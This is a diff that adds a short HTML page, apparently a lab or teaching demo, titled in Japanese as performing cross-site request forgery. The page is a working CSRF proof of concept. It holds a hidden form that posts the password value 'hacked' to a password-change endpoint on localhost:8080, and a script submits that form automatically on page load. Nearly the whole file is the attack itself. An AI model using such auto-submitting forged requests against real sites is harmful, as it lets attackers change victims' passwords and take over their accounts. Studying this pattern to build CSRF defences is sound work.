@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>クロスサイトリクエストフォージェリしますよ</title>
+</head>
+<body>
+
+<h2>クロスサイトリクエストフォージェリしますよ</h2>
+
+<!--自動送信用フォーム
+action:攻撃対象URL（パスワード変更画面）
+method="post":
+POST送信を行う-->
+
+<form id="f"
+      action="http://localhost:8080/injection/password-change"
+      method="post">
+    <!--
+    hidden:画面には表示されない入力欄-->
+    <input type="hidden"
+           name="password"
+           value="hacked">
+
+</form>
+
+</form>
+
+<script>
+document.getElementById("f").submit();
+</script>
+
+</body>
+</html>
